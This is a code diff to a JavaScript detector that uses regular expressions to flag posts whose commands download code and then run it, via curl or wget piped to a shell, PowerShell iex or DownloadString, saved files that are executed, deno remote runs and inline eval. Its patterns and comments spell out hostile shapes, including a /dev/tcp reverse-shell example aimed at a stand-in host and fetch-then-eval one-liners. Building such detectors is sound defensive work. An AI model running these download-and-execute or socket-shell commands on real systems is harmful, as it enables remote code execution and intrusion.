 const RUNS_VARIABLE = new RegExp([
-  `(?:\\biex|\\binvoke-expression|\\[scriptblock\\]::create\\(|\\beval|\\b(?:ba|z|da)?sh\\s{1,3}-c|\\b(?:ba|z|da)?sh\\s{0,3}<<<)[\\s("'&{$]{0,8}${STAND_IN}`,
-  `${STAND_IN}(?:\\.content)?["']?\\)?\\s{0,3}\\|\\s{0,3}(?:sudo\\s{1,3})?(?:iex|invoke-expression|(?:ba|z|da)?sh|python3?)\\b`,
+  // python3 -c "$V", bash <(echo "$V")
+  `\\b(?:python[\\d.]{0,5}|perl|ruby|node|php|osascript)(?:\\s{1,3}-\\w{1,8}){0,2}\\s{1,3}-\\w{0,3}[cer]\\s{0,3}["']?${STAND_IN}`,
+  `(?:(?<![\\w.-])(?:(?:ba|z|da|k)?sh|source|python[\\d.]{0,5}|perl|ruby|node)|(?:^|[;&|]\\s{0,3}|\\n\\s{0,3})\\.)(?:\\s{1,3}-\\w{1,8}){0,2}\\s{1,3}<\\(\\s{0,3}(?:echo|printf|cat\\s{0,3}<<<)\\s[^\\n;|)]{0,40}?${STAND_IN}`,
+  `(?:\\biex|\\binvoke-expression|\\[scriptblock\\]::create\\(|\\beval|\\b(?:ba|z|da)?sh\\s{1,3}-c|\\b(?:ba|z|da)?sh\\s{0,3}<<<|\\.(?:invokescript|addscript)\\(|\\b(?:powershell|pwsh)(?:\\.exe)?\\s[^\\n;|]{0,60}?-c\\w{0,6}\\s)[\\s("'&{$]{0,8}(?:\\[string\\]\\s{0,3})?${STAND_IN}`,
+  `${STAND_IN}(?:\\.content)?["']?\\)?\\s{0,3}\\|[^\\n;|]{0,40}(?:\\|\\s{0,3})?\\b(?:iex|invoke-expression|pwsh|powershell)\\b`,
+  `${STAND_IN}(?:\\.content)?["']?\\)?\\s{0,3}\\|\\s{0,3}(?:sudo\\s{1,3})?(?:/[\\w/]{1,20}/)?(?:env\\s{1,3})?(?:iex|invoke-expression|(?:ba|z|da)?sh|python3?(?!\\s{1,3}-[cm]\\b(?![^\\n]{0,300}\\b(?:exec|eval)\\b))|osascript)\\b`,
 ].join('|'), 'i');
 
-/** Is this file started by one of these commands? `lines` is in lower case. */
-function runsFile(name, lines) {
-  const parts = lines.split(name.toLowerCase());
+let room = 0; // letters that may still be read for the names of files, in one post
+/** Is this file started by one of these commands, maybe under a new name? `lines` is in lower case. */
+function runsFile(file, lines) {
+  const names = new Set([file]); // a copy goes to the end, so it gets its turn as well
+  for (const name of names) {
+    if ((room -= lines.length) < 0) return false;
+    if (runsName(name, lines, (copy) => names.add(copy.toLowerCase()))) return true;
+  }
+  return false;
+}
+function runsName(name, lines, copied) {
+  const letter = /^\w$/.test(name);
+  const parts = lines.split(letter ? new RegExp(`(?<=^|[\\s;&|("'\`<>]|\\.[\\\\/])${name.toLowerCase()}(?=$|[\\s;&|)"'\`])`, 'm') : name.toLowerCase());
   if (parts.length < 3) return false; // named by the download alone
   const marked = parts.join(STAND_IN);
-  return RUNS_FILE.test(marked) || (/[\\/]/.test(name) && RUNS_PATH.test(marked)) || (/\.(?:exe|bat|cmd|ps1|msi|vbs|hta|com|scr)$/i.test(name) && RUNS_BY_NAME.test(marked));
+  if (MAY_RENAME.test(lines)) for (const m of marked.matchAll(RENAMES)) {
+    const next = fileName(m[1] ?? m[2] ?? m[3]);
+    if (next && next !== STAND_IN) copied(next.replaceAll(STAND_IN, name));
+  }
+  if (letter) return RUNS_LETTER.test(marked);
+  // sh "$PWD"/a and sh /tmp/"a"
+  const plain = marked.replace(/(?<=[\\/])["']|["'](?=[\\/])/g, '');
+  const itself = !DATA.test(name) || lines.includes('chmod');
+  const runs = (text) => RUNS_FILE.test(text) || (itself && (RUNS_ITSELF.test(text) || (/[\\/]/.test(name) && RUNS_PATH.test(text)))) || (/\.(?:exe|bat|cmd|ps1|msi|vbs|hta|com|scr)$/i.test(name) && RUNS_BY_NAME.test(text))
+    || (/\.(?:app|m?pkg|dmg|command|sh|scpt|workflow|desktop|run|appimage)$/i.test(name) && OPENS.test(text)) || (lines.includes('chmod') && OPENS.test(text));
+  return runs(marked) || (plain !== marked && runs(plain));
 }
 
-/** Is the text that was put into this variable run later? `lines` is in lower case. */
-function runsVariable(name, lines) {
-  const v = name.toLowerCase();
-  if (!lines.includes(`$${v}`) && !lines.includes(`\${${v}`)) return false;
-  return RUNS_VARIABLE.test(lines.replace(/\$\{?(\w+)\}?/g, (all, word) => (word === v ? STAND_IN : all)));
+// A post is read in several ways that differ in a few lines, so most questions come again and again
+const answers = new Map();
+function startsFile(name, lines) {
+  const word = name.toLowerCase();
+  if (lines.indexOf(word, lines.indexOf(word) + 1) < 0) return false; // named by the download alone
+  const key = `${name}\n${lines}`;
+  if (!answers.has(key)) {
+    if (answers.size >= 300) answers.clear();
+    answers.set(key, runsFile(name, lines));
+  }
+  return answers.get(key);
+}
+
+/** Is the text that was put into one of these variables run later? `lines` is in lower case. */
+function runsVariable(names, lines) {
+  let there = false;
+  const marked = lines.replace(/\$\{?(\w+)\}?/g, (all, word) => { if (!names.has(word)) return all; there = true; return STAND_IN; });
+  return there && RUNS_VARIABLE.test(marked);
+}
+
+const EVERY_WRITE = [every(SAVES.writes), every(SAVES.text), EVERY_REDIRECT, every(SAVES.pipe)];
+// y=$x, $y = $x.Content, y=$(echo "$x")
+const COPY = /(?<![\w$-])\$?(\w{1,40})\s{0,3}=\s{0,3}(?:\$\(\s{0,3}(?:echo|printf\s{1,3}["']?%s["']?)\s{1,3})?["'({]{0,3}(?:\[string\]\s{0,3})?\$\{?(\w{1,40})\}?["')}]{0,3}(?:\.content|\.tostring\(\))?["')}]{0,3}(?=\s{0,3}(?:[;&|\n]|$))/gi;
+const commands = new Map(); // of a line, what each command writes and which variables stand in it. The same lines follow many downloads.
+function writesOf(line) {
+  if (!commands.has(line)) {
+    if (commands.size >= 2000) commands.clear();
+    commands.set(line, !line.includes('$') ? [] : (line.match(COMMANDS) ?? []).filter((x) => x.length <= 4000 && x.includes('$')).map((x) => {
+      const plain = x.replace(NO_FILE, ' ');
+      const files = EVERY_WRITE.flatMap((re) => [...plain.matchAll(re)].map((m) => m[1]));
+      for (const m of plain.matchAll(TEES)) files.push(...m[1].split(/\s+/).filter((w) => w && w[0] !== '-').map((w) => w.replace(/["']/g, '')));
+      return { names: new Set([...x.toLowerCase().matchAll(/\$\{?(\w+)/g)].map((m) => m[1])), files: files.map(fileName), copies: [...x.matchAll(COPY)].map((m) => [m[1].toLowerCase(), m[2].toLowerCase()]) };
+    }));
+  }
+  return commands.get(line);
+}
+/** Names of the files that these variables are written to: Set-Content a.ps1 $x. A variable that gets the text of one of them is added to `names`. */
+function writtenTo(names, lines) {
+  const files = new Set();
+  for (const line of names.size ? lines : []) for (const command of writesOf(line)) {
+    if (![...command.names].some((x) => names.has(x))) continue;
+    for (const [to, from] of command.copies) if (names.has(from)) names.add(to);
+    for (const file of command.files) files.add(file);
+  }
+  return [...files];
+}
+
+/** f=/tmp/a; curl -o /tmp/a x; sh $f names one file in two ways */
+function pathsFilledIn(text) {
+  const paths = new Values();
+  for (const { index, 1: name, 3: path } of text.matchAll(/(?<![\w$:-])([a-z_]\w{0,20})=(["']?)((?:~|\.{1,2}|\$home)?\/?[\w.-]{1,60}(?:\/[\w.-]{1,60}){0,8})\2(?=[\s;&)]|$)/gi)) if (/[/.]/.test(path)) paths.set(name, index, path);
+  if (!paths.size) return text;
+  let left = 60_000;
+  return text.replace(/\$(?:\{(\w{1,21})\}|(\w{1,21}))/g, (all, a, b, at) => { const path = paths.get(a ?? b, at); return path === undefined || (left -= path.length) < 0 ? all : path; });
 }
 
 /**
  * @param {string[]} segments code blocks and lines of the post
  * @returns {{id: string, command: string}[]} the downloads that a later step runs
  */
-function steppedDownloads(segments) {
-  if (!segments.some((s) => FETCH.test(s) || /downloadfile|downloadstring/i.test(s))) return [];
-  const lines = unfold(foldLookalikes(commandLines(segments).join('\n').slice(0, 60_000))).replaceAll(STAND_IN, ' ').split('\n');
+function steppedDownloads(segments, limit = FOLD_LIMIT) {
+  if (!segments.some((s) => MAY_FETCH.test(s) || HAS_VARIABLE.test(s))) return [];
+  const both = (ways) => [...new Map(ways.flat().map((x) => [`${x.id} ${x.command}`, x])).values()];
+  const JOINS = /([^\s\\^])(?:[\\^]\n)+/g; // a word that goes on in the next line, or in plain text the end of one
+  if (segments.some((s) => s.search(JOINS) >= 0)) return both(['', '\n'].map((x) => steppedDownloads(segments.map((s) => s.replace(JOINS, `$1${x}`)), limit)));
+  const written = foldLookalikes(commandLines(segments).join('\n').slice(0, 140_000));
+  const plain = unfold(written, limit);
+  // read twice, in pieces that end elsewhere, when that makes a difference
+  if (limit === FOLD_LIMIT && written.length > FOLD_LIMIT && unfold(written, limit / 2) !== plain) return both([limit - 1, limit / 2].map((x) => steppedDownloads(segments, x)));
+  const lines = pathsFilledIn(plain.replaceAll(STAND_IN, ' ')).replace(/>\|/g, '>') // for a file that is there already
+    .replace(/"(?!-|(?:@?curl|start|call|cmd)\b)(?![^"\n]{0,100}(?:\s[-/]|:\/\/))[^"\n&|<>]{1,100}\.(?:bat|cmd|exe|ps1|vbs|js|hta|msi|txt|dat|tmp|log)"/gi, (name) => name.replaceAll(' ', '_'))
+    .replace(/"(?:~\/|\.\/|\$\w{1,20}\/|\/(?:tmp|var|users|home|private|opt)\/)(?:[^"\n&|<>;:]{0,80}\/)?[^"\n&|<>;:/]{1,60}"/g, (name) => name.replaceAll(' ', '_')).split('\n');
   const lower = lines.map((l) => l.toLowerCase());
-  const out = [];
-  for (const [i, line] of lines.entries()) {
-    if (out.length >= 5) break;
-    if (line.length > 4000 || !(FETCH.test(line) || /\.download(?:file|string)\(/i.test(line))) continue;
-    const id = PS.test(line) ? 'ps-download-run' : 'shell-download-run';
-    const rest = lower.slice(i, i + 60).join('\n');
-    const variable = /^(?:\$|export\s{1,3}|local\s{1,3})?(\w{1,40})\s{0,3}=\s{0,3}(?=.{0,200}(?:curl|wget|irm|iwr|invoke-|downloadstring))/i.exec(line)?.[1];
-    const file = savedFile(line);
-    // "| iex" alone in the next step
-    const piped = /^\|\s{0,3}(?:sudo\s{1,3})?(?:iex|invoke-expression|(?:ba|z|da)?sh|python3?)\b/i.test(lines[i + 1] ?? '');
-    if (piped || (variable && runsVariable(variable, rest)) || (file && runsFile(file, rest))) out.push({ id, command: line });
+  room = 12_000_000;
+  const out = new Map(); // all of them, or a few known ones in front would hide the one that counts
+  for (const [i, all] of lines.entries()) {
+    // a very long line in pieces that overlap
+    for (let from = 0; from === 0 || from < all.length - 1000; from += 3000) {
+      const line = all.length > 4000 ? all.slice(from, from + 4000) : all;
+      if (FETCH.test(line) || METHOD.test(line)) {
+        const found = runsLater(line, [lower[i].slice(from), ...lower.slice(i + 1, i + 60)].join('\n'), lines.slice(i + 1, i + 60));
+        if (found) out.set(line, { id: PS.test(line) ? 'ps-download-run' : 'shell-download-run', command: line });
+      }
+      if (all.length <= 4000) break;
+    }
   }
-  return out;
+  return [...out.values()];
+}
+
+/** Does this line save or store a download that it runs itself, or one of the next lines? `rest` has all of them in lower case. */
+function runsLater(line, rest, next) {
+  const variables = new Set([...line.matchAll(/(?<=^|[|{(;=&"':]\s{0,3}|\b(?:then|do|else)\s{1,3})(?:\$|export\s{1,3}|local\s{1,3})?(\w{1,40})\s{0,3}=\s{0,3}(?=[^;]{0,200}(?:curl|wget|irm|iwr|invoke-|download(?:string|data)|webrequest\]|httpclient|openread))/gi)].map((m) => m[1].toLowerCase()).filter((x) => x !== 'null'));
+  // "| iex" alone in the next step. No `curl | sh`, and no `| bash` either, is talk about it.
+  if (line[0] !== '|' && /[\w%}]\.\w|\/\/|[$%@]/.test(line) && /^\|\s{0,3}(?:sudo\s{1,3})?(?:iex|invoke-expression|(?:ba|z|da)?sh|python3?)\b/i.test(next[0] ?? '')) return true;
+  const written = writtenTo(variables, [...line.split(/;|&&/).slice(1), ...next]);
+  if (variables.size && runsVariable(variables, rest)) return true;
+  const files = [...savedFiles(line), ...written];
+  return [...new Set(files.filter(Boolean))].some((file) => startsFile(file, rest));
 }
 
 
 const MAX_INPUT = 140_000; // the longest GitHub text is a release note, 125,000 characters
 // brackets count in pairs, as in fix(1).zip
-const URL_RE = /https?:\/\/(?:\[[\da-f:.]{2,45}\][^\s<>"'`|)\]};,]{0,500}|(?:\([^\s<>"'`|()\]};,]{0,100}\)|[^\s<>"'`|)\]};,]){3,500})/gi;
-const TARGET = '(https?:\\/\\/(?:\\([^\\s()<>]{0,100}\\)|[^\\s)>]){3,500})';
+const URL_RE = /https?:\/\/(?:\[[\da-f:.]{2,45}\][^\s<>"'`|)\]};,]{0,500}|(?:\([^\s<>"'`|()\]};,]{0,100}\)|[^\s<>"'`|)\]};,]){3,8000})/gi;
+const TARGET = '(https?:\\/\\/(?:\\([^\\s()<>]{0,100}\\)|[^\\s)>]){3,8000})';
 
 const FETCHERS = 'irm|iwr|invoke-restmethod|invoke-webrequest|start-bitstransfer|curl(?:\\.exe)?|wget(?:\\.exe)?';
-const PS_FETCH = new RegExp(`\\b(?:${FETCHERS}|downloadstring|downloadfile|downloaddata|openread|getstringasync|getbytearrayasync|resolve-dnsname|winhttprequest|xmlhttp)\\b`, 'i');
+const PS_FETCH = new RegExp(`\\b(?:${FETCHERS}|download(?:string|file|data)(?:task)?(?:async)?|openread(?:task)?(?:async)?|get(?:string|bytearray|stream)?async|(?:http)?webrequest\\]::create|resolve-dnsname|winhttprequest|xmlhttp)\\b`, 'i');
 // PowerShell is fine with an address that has no https://
-const LABEL = '[a-z0-9\\u00a1-\\uffff][a-z0-9\\u00a1-\\uffff-]{0,62}';
+const LABEL = '(?:[a-z0-9_\\u00a1-\\uffff]|%[2-7][\\da-f])(?:[a-z0-9_\\u00a1-\\uffff-]|%[2-7][\\da-f]){0,62}';
 // a name, or an address as [2001:db8::1], 3405803781 or 0xCB007105
-const HOST = `(?:${LABEL}(?:[.\\u3002]${LABEL}){1,5}|\\[[\\da-f:.]{2,45}\\]|\\d{8,10}|0x[\\da-f]{8})`;
-const BARE_HOST = new RegExp(`\\b(?:${FETCHERS})\\s{1,5}(?:-\\w{1,20}(?:\\s{1,5}|:\\s{0,3})){0,6}["']{0,2}(${HOST}(?::\\d{1,5})?(?:[/?][^\\s"'\`|);]{0,200})?)(?=["'\`\\s)|;]|$)`, 'gi');
+const HOST = `(?:${LABEL}(?:(?:[.\\u3002]|%2e)${LABEL}){1,5}|\\[[\\da-f:.]{2,45}\\]|\\d{8,10}|0x[\\da-f]{8})`;
+const BARE_HOST = new RegExp(`\\b(?:${FETCHERS})\\s{1,5}(?:-[\\w-]{1,20}(?:\\s{1,5}|:\\s{0,3})(?:[\\w/]{1,20}\\s{1,5})?){0,6}["']{0,2}(?:https?:/(?!/))?(${HOST}\\.?(?::\\d{1,5})?(?:[/?#][^\\s"'\`|);]{0,200})?)(?=["'\`\\s)}|;^]|$)`, 'gi');
 // the word has to be the command itself, not "curl" in a sentence
 const COMMAND_FETCH = new RegExp(`(?:^|[^\\w.-])(?:${FETCHERS})(?=["']?(?:\\s|$))([\\s\\S]{0,4000})`, 'i');
-const BUILT_ADDRESS = new RegExp(`\\b(?:${FETCHERS})\\s{1,5}(?:-\\w{1,20}\\s{1,5}){0,6}["']?[($]|\\bdownload(?:string|file|data)\\s{0,3}\\(\\s{0,3}[($]`, 'i');
+const BUILT_ADDRESS = new RegExp(`\\b(?:${FETCHERS})\\s{1,5}(?:-[\\w-]{1,20}(?::|\\s{1,5})(?:[\\w./]{1,30}\\s{1,5})?){0,6}["']?(?:https?:\\/\\/)?[($@]|\\b(?:download(?:string|file|data)(?:task)?(?:async)?|openread(?:task)?(?:async)?|get(?:string|bytearray|stream)?async|webrequest\\]::create)\\s{0,3}(?:\\.invoke)?[\\s(]{1,4}["']?[($@]`, 'i');
 const JOINED = /-join\b|\[string\]::(?:join|concat|format)|["']\s{0,3}-f\s{0,3}["'$]|-replace\b|\.(?:replace|substring|insert|remove)\(|\[array\]::reverse|\[-1\.\.|["')\w]\s{0,3}\+\s{0,3}["'($]/i;
-// iex is also the Elixir shell, so leave `iex -S mix` and `iex>` prompts alone
-const PS_RUN = /\biex\b(?!\s*(?:>|\(\d+\)>|-S\b|--))|\binvoke-expression\b|\[scriptblock\]::create|\bstart-process\b|\bsaps\b|\binvoke-item\b|&\s{0,3}\(?["']?\$\w|\|\s{0,5}(?:powershell|pwsh|cmd)(?:\.exe)?\b|\[(?:system\.)?reflection\.assembly\]::load|\binvoke-command\b|(?:^|[;|&]\s{0,5})\.\s{1,3}["']?\$\w|[&.]\s{0,3}\(\s{0,3}(?:gcm|gal|get-command|get-alias)\s{1,3}["']?[\w-]{0,20}[*?[]|[&.]\s{0,3}\(\s{0,3}['"][^\n|;]{1,20}[^\n;]{1,60}\)\s{0,3}\(\s{0,3}(?:irm|iwr|invoke-(?:rest|web)\w{3,10})\b|\.(?:invokescript|addscript)\s{0,3}\(/i;
-const PS_HINT = /\b(?:powershell|pwsh|irm|iwr|iex|invoke-\w{3,20}|new-object|downloadstring)\b/i;
+// iex is also the Elixir shell, so leave `iex -S mix` and `iex>` prompts alone. Behind a | it is no prompt.
+const PS_RUN = /\biex\b(?![^\S\n]*(?:(?<!\|\s{0,9}(?:[&.]\s{0,3})?iex[^\S\n]{0,9})>|\(\d+\)>|-S\b|--\w))|\binvoke-expression\b|\bscriptblock\]::create|\bstart-process\b|\bsaps\b|\binvoke-item\b|&\s{0,3}\(?["']?\$\w|\|\s{0,5}(?:powershell|pwsh|cmd)(?:\.exe)?\b|\[(?:system\.)?reflection\.assembly\]::load|\binvoke-command\b|(?:^|[;|&]\s{0,5})\.\s{1,3}["']?\$\w|[&.]\s{0,3}\(\s{0,3}(?:gcm|gal|get-command|get-alias)\s{1,3}["']?[\w-]{0,20}[*?[]|[&.]\s{0,3}\(\s{0,3}['"][^\n|;]{1,20}[^\n;]{1,60}\)\s{0,3}\(\s{0,3}(?:irm|iwr|invoke-(?:rest|web)\w{3,10})\b|\.(?:invokescript|addscript)\s{0,3}\(|\b(?:powershell|pwsh)(?:\.exe)?\s[^\n;|]{0,80}?-c(?:o\w{0,6})?\s{1,3}(?:["']?\$(?:\(|\{?\w{1,40}\}?(?![\w.:]|\s{0,3}=)))/i;
+const PS_HINT = /\b(?:powershell|pwsh|irm|iwr|iex|invoke-\w{3,20}|new-object|downloadstring|scriptblock|webclient|httpclient|executioncontext)\b/i;
 const FOLDER = '(?:\\/[\\w./-]{0,60}\\/)?';
 // "| python3 -c 'print(...)'" and "| python3 parse.py" only read the answer, unless the code runs what it gets
-const READS = `(?![\\d.]{0,5}\\s{1,5}(?:-m\\s{1,3}json\\.tool\\b|(?:-\\w{1,8}\\s{1,3}){0,3}-\\w{0,6}[cep]\\b(?![\\s\\S]{0,1500}(?:exec|eval|\\b(?:system|popen|spawn|subprocess|child_process|passthru|qx|vm|runpy|importlib|getattr|globals|__\\w{1,20}__|new\\s{1,3}function)\\b))|[\\w./~-]{1,100}\\.(?:py|m?js|rb|pl|php)\\b))`;
+const READS = `(?![\\d.]{0,5}[^\\S\\n]{1,5}(?:-m\\s{1,3}json\\.tool\\b|(?:-\\w{1,8}\\s{1,3}){0,3}-\\w{0,6}[cep]\\b(?![\\s\\S]{0,1500}(?:exec|eval|\\b(?:system|popen|spawn|subprocess|child_process|passthru|qx|vm|runpy|importlib|getattr|globals|__\\w{1,20}__|new\\s{1,3}function)\\b))|[\\w./~-]{1,100}\\.(?:py|m?js|rb|pl|php)\\b))`;
 const STARTERS = 'sudo|doas|exec|nohup|command|time|timeout|nice|setsid|stdbuf|busybox';
-const INTERPRETER = `(?:[({]\\s{0,3}(?:cd\\s[^\\n|&;]{1,60}(?:&&|;)\\s{0,3})?)?(?:(?:${STARTERS})\\s{1,5}(?:(?:-[ugpn]\\s{1,3}[\\w-]{1,32}|-[\\w=-]{1,30}|\\d{1,6}[smhd]?)\\s{1,5}){0,4}){0,3}(?:${FOLDER}env\\s{1,5})?(?:\\w{1,40}=\\S{0,80}\\s{1,5}){0,4}["'\\\\]?${FOLDER}(?:(?:(?:ba|z|da|k|fi|a|c|tc)?sh|osascript)\\b|\\$\\{?SHELL\\b|(?:\\.|source)\\s{1,3}/dev/(?:stdin|fd/0)\\b|(?:python3?|perl|ruby|node|php)\\b${READS})`;
+// they take a program from a pipe only when nothing else stands behind them, or a -
+const BY_PIPE = `(?:(?:npx|bunx)\\s{1,3}(?:-\\w{1,5}\\s{1,3}){0,2})?tsx(?=\\s{0,3}(?:$|[\\n;&|)"'\`]|-(?![\\w-])))|(?:lua|tclsh|crontab|bun(?:\\s{1,3}run)?|deno\\s{1,3}run(?:\\s{1,3}-{1,2}[\\w=-]{1,30}){0,6})\\s{1,3}-(?![\\w-])|at\\s{1,3}(?:now|midnight|noon|teatime)\\b|wsl(?:\\.exe)?(?=\\s{0,3}(?:$|[\\n;&|)"'\`]))`;
+const INTERPRETER = `(?:[({]\\s{0,3}(?:cd\\s[^\\n|&;]{1,60}(?:&&|;)\\s{0,3})?)?(?:(?:${STARTERS}|wsl(?:\\.exe)?)\\s{1,5}(?:(?:-[ugpn]\\s{1,3}[\\w-]{1,32}|-[\\w=-]{1,30}|\\d{1,6}[smhd]?)\\s{1,5}){0,4}){0,3}(?:${FOLDER}env\\s{1,5})?(?:\\w{1,40}=\\S{0,120}\\s{1,5}){0,4}["'\\\\]?${FOLDER}(?:(?:(?:ba|z|da|k|fi|a|c|tc)?sh|osascript)\\b|\\$\\{?SHELL\\b|(?:\\.|source)\\s{1,3}/dev/(?:stdin|fd/0)\\b|(?:python3?|perl|ruby|node|php)\\b${READS}|${BY_PIPE})`;
 // they pass on what they get
 const FILTER = `\\s{0,5}(?:sudo\\s{1,5})?${FOLDER}(?:tee|tac|rev|cat|head|tail|gunzip|g?zip|zcat|xz|unxz|xzcat|bunzip2|bzip2|bzcat|zstd|unzstd|zstdcat|lz4|brotli|funzip|tar|gpg|pv|tr|sed|awk|grep|cut|jq|sort|uniq|fold|iconv|dos2unix|base64|base32|xxd|openssl|perl|python3?|ruby|node|php)\\b`;
 // a | in quotes does not end the command, as in sed 's|a|b|'. A \| does, because a table on GitHub needs the \ and does not show it.
 const QUOTED = `(?:[^\\n|'"\\\\]|\\\\(?:[^\\n|]|(?=\\|))|'(?:[^'\\n]{0,300}'|(?![^'\\n]{0,300}'))|"(?:(?:[^"\\\\\\n]|\\\\[^\\n]){0,300}"|(?!(?:[^"\\\\\\n]|\\\\[^\\n]){0,300}")))`;
-const pipeInto = (before, char) => new RegExp(`${before}\\b(?:curl|wget)\\b${char}{0,600}(?:\\|&?(?:${FILTER}${char}{0,120}\\|&?){0,20}(?:\\s{0,5}tee\\b${char}{0,120}>\\()?|>\\s{1,3}>\\()\\s{0,5}${INTERPRETER}`, 'i');
+const pipeInto = (before, char, from = '\\b(?:curl|wget)\\b') => new RegExp(`${before}${from}${char}{0,600}(?:\\|&?(?:${FILTER}${char}{0,120}\\|&?){0,20}(?:\\s{0,5}tee\\b${char}{0,120}>\\()?|>\\s{1,3}>\\()\\s{0,5}${INTERPRETER}`, 'i');
 // where the whole command stands in quotes, the next quote ends it: echo 'curl ...' | sh
 const SH_PIPES = [pipeInto('', QUOTED), pipeInto(`["'][^"'\\n|]{0,80}`, '[^\\n|]')];
+// other programs that fetch text. Some of their names are plain words, so there has to be an address behind them.
+const OTHER_PIPES = pipeInto('(?:^|[;&|(`$]\\s{0,3}|\\n\\s{0,8})(?:sudo\\s{1,3})?', QUOTED, `${FOLDER}(?:nc|ncat|netcat|telnet|socat|ssh|dig|nslookup|lynx|w3m|fetch|ftp|https?|xhs?|curlie|aria2c|axel|wget2|openssl\\s{1,3}s_client)\\s(?=[^\\n|]{0,300}[\\w-]\\.[\\w-])`);
+// bash </dev/tcp/x.example/80. A test whether a port is open looks almost the same, but runs nothing that comes back.
+const SOCKET_SHELL = /(?:^|[^\w.-])(?:ba|z|da|k)?sh(?:\s{1,3}-i)?\s{0,3}(?:\d?[<>]{1,2}&?|&>)\s{0,3}\/dev\/(?:tcp|udp)\/[^\s/]{1,200}\/\d|\/dev\/(?:tcp|udp)\/[^\s/]{1,200}\/\d{1,5}[^\n|;&]{0,200}\|\s{0,3}(?:sudo\s{1,3})?(?:ba|z|da|k)?sh\b|\bexec\s{1,3}(\d{1,3})<>\s{0,3}\/dev\/(?:tcp|udp)\/[\s\S]{0,300}[^\w.-](?:ba|z|da|k)?sh\b[^\n]{0,20}<&\s{0,2}\1|\bexec\s{1,3}(\d{1,3})<>\s{0,3}\/dev\/(?:tcp|udp)\/[\s\S]{0,400}<&\s{0,2}\2(?!\d)[^\n]{0,80}\|\s{0,3}(?:(?:sudo\s{1,3})?(?:ba|z|da|k)?sh\b|while\s{1,3}read\s{1,3}(?:-r\s{1,3})?(\w{1,20})\s{0,3};\s{0,3}do\s{1,3}["']?\$\{?\3\b)/i;
+// Deno runs an address without a download of its own. With these flags the program may do anything.
+const DENO_RUN = /\bdeno(?:\.exe)?\s{1,3}(?:run\s{1,3})?(?=[^\n;|&]{0,200}(?<=\s)(?:-[a-z]{0,4}A[a-z]{0,4}|--allow-(?:all|run|ffi))(?![\w-]))(?=[^\n;|&]{0,300}\s["']?https?:\/\/(?!deno\.land\/|jsr\.io\/|esm\.sh\/))/;
+// php -r "eval(file_get_contents('https://...'));"
+const INLINE_CODE = /\b(?:node|bun|perl|ruby|php|py(?:thon)?[\d.]{0,5})(?:\.exe)?\s{1,3}(?:-[\w:=-]{1,30}\s{1,3}){0,3}-\w{0,3}[cer]\s{0,3}["'](?=[^\n]{0,600}https?:\/\/\w)(?=[^\n]{0,600}\b(?:fetch|get|open|urlopen|file_get_contents|request)\s{0,2}[("'])[^\n]{0,600}\b(?:eval|exec|system|runinthiscontext|new\s{1,3}function)\b/i;
+const PS_ARGUMENT = /\b(?:powershell|pwsh)(?:\.exe)?\s{1,3}(?:-\w{1,20}(?:\s{1,3}(?!-)\w{1,20})?\s{1,3}){0,6}(?:(?:[$&]?\(|&?\{)\s{0,3}){1,5}(?:irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget)(?:\.exe)?\s(?:[^)\n]|(?<=\|[ \t]{0,3})\n){1,400}\)(?:\.(?:content|tostring\(\)))?\s{0,3}(?:$|-join\b|["'`;&|)}\n])|\b(?:powershell|pwsh)(?:\.exe)?\s[^\n;|(]{0,80}?-c(?:o\w{0,6})?\s{1,3}[$&]?\((?:[^\n;]|(?<=\|[ \t]{0,3})\n){0,300}\b(?:download(?:string|data)(?:taskasync)?|webrequest\]::create|getstringasync|openread)\b/i;
 const CURL_TALK = /\b(?:curl|wget)(?:\s{1,3}-{1,2}[\w-]{1,20}){0,4}\s{0,3}(?:\.{2,3}|<[\w -]{1,20}>|url)?\s{0,3}\|/i;
-const SH_SUBST = /\b(?:(?:ba|z|da)?sh\s{1,5}-c|eval|source|python3?\s{1,5}-c|osascript\s{1,5}-e)\s{1,5}["']?(?:\$\(|<\(|`)\s{0,5}(?:curl|wget)\b|(?:\b(?:ba|z|da)?sh|\bsource|(?:^|[;&]\s{0,3})\.)\s{1,5}<\(\s{0,5}(?:curl|wget)\b|\b(?:ba|z|da)?sh\s{0,3}<<<\s{0,3}["']?(?:\$\(|`)\s{0,5}(?:curl|wget)\b/im;
+const GET = `(?:!\\s{1,3})?(?:(?:${STARTERS}|env|xargs|builtin)\\s{1,3}(?:-[\\w=-]{1,20}\\s{1,3}){0,3}|\\w{1,30}=[^\\s;|&]{0,120}\\s{1,3}){0,4}(?:\\$\\(\\s{0,3}(?:echo|which|command\\s{1,3}-v)\\s{1,3})?[\"'\\\\]?${FOLDER}(?:curl|wget2?|curlie|aria2c)\\b`;
+const SH_SUBST = new RegExp(`\\b(?:(?:ba|z|da)?sh\\s{1,5}-c|eval|source|(?:python3?|perl|ruby|node|php|osascript)\\s{1,5}-[cer])\\s{1,5}["']?(?:\\$\\(|<\\(|\`)\\s{0,5}${GET}|(?:\\b(?:ba|z|da)?sh|\\bsource|\\b(?:python[\\d.]{0,5}|perl|ruby|node|php|osascript)|(?:^\\s{0,8}(?:(?:[-*+>$%]|#{1,6}|\\d{1,2}[.)])\\s{1,4}){0,2}|[;&|({"'\`:]\\s{0,3}|\\b(?:then|do|else)\\s{1,3})\\.)\\s{1,5}[<=]\\(\\s{0,5}${GET}|\\b(?:ba|z|da)?sh\\s{0,3}<<<\\s{0,3}["']?(?:\\$\\(|\`)\\s{0,5}${GET}`, 'im');
 const SH_FETCH = /\b(?:curl|wget)\b[^\n]{0,600}/i;
 const SH_THEN_RUN = /\bchmod\s{1,5}(?:\+x|[0-7]{3,4}|[ua]\+x)\b[^\n]{0,200}(?:&&|;|\n)\s{0,5}(?:sudo\s{1,5})?(?:\.\/|\/tmp\/|~\/|\$)/i;
 // curl -o a.dmg ... && hdiutil attach ... && open /Volumes/...
 const DISK_THEN_RUN = /\b(?:curl|wget)\b[^\n]{0,400}\.(?:dmg|iso)\b[^\n]{0,300}(?:&&|;|\n)\s{0,5}hdiutil\s{1,3}(?:attach|mount)\b[^\n]{0,300}(?:&&|;|\n)\s{0,5}open\b/i;
 const PYTHON_FETCH = /\bpython[\d.]{0,5}(?:\.exe)?\s{1,3}(?:-\w{1,3}\s{1,3}){0,2}-\w{0,3}c\s(?=[^\n]{0,600}https?:\/\/\w)[^\n]{0,400}\b(?:exec|eval)\s{0,2}\([^\n]{0,200}\b(?:urlopen|requests\s{0,2}\.\s{0,2}get|httpx\s{0,2}\.\s{0,2}get)\b/i;
